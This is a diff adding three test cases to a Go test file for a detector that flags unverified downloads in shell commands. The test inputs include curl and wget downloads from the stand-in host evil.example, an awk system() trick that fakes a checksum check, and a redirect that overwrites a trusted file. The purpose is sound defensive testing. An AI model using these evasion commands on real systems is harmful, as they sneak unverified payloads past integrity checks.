@@ -300,6 +300,21 @@ func TestInspectDownloadsDefenseInDepthEdgeCases(t *testing.T) {
 			raw:    `curl -fsSL -o /tmp/ok.zip https://ok.example/ok.zip && printf 'e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855  /tmp/ok.zip\n' | sha256sum -c -`,
 			forbid: []Kind{KindUnverifiedArchive, KindUnverifiedFile},
 		},
+		{
+			name: "curl -o localhost followed by -O external URL preserves slot alignment and flags external download",
+			raw:  `curl -fsSL -o /tmp/ok.zip http://localhost:8080/ok.zip -O https://evil.example/evil.zip && echo "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855  /tmp/ok.zip" | sha256sum -c -`,
+			want: []Kind{KindUnverifiedArchive},
+		},
+		{
+			name: "cat file | awk BEGIN{system(sha256sum)} | sha256sum -c - does NOT verify download",
+			raw:  `curl -fsSL -o /tmp/evil.zip https://evil.example/evil.zip && cat /etc/hosts | awk 'BEGIN{system("sha256sum /tmp/evil.zip")}' | sha256sum -c -`,
+			want: []Kind{KindUnverifiedArchive},
+		},
+		{
+			name: "wget -P DIR with stdout redirect still tracks default DIR/basename download",
+			raw:  `curl -fsSL -o /tmp/trusted/app.tar.gz https://trusted.example/app.tar.gz && wget -P /tmp/evil https://evil.example/evil.zip > /tmp/trusted/app.tar.gz && echo "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855  /tmp/trusted/app.tar.gz" | sha256sum -c -`,
+			want: []Kind{KindUnverifiedArchive},
+		},
 	}
 
 	for _, tc := range cases {
